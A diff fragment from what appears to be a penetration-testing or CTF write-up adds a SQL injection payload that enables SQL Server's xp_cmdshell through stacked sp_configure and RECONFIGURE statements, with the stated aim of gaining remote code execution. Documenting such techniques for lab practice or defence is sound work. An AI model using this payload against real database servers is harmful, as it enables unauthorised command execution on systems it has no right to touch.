@@ -312,7 +312,12 @@ Now i can move on and enable `xp_cmdshell` and get RCE
 ![](Pasted%20image%2020261204190911.png)
 
 ```python
+'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE; -- -
 ```
+
+Now i can enable `xp_cmdshell`
+
+
 
 
 
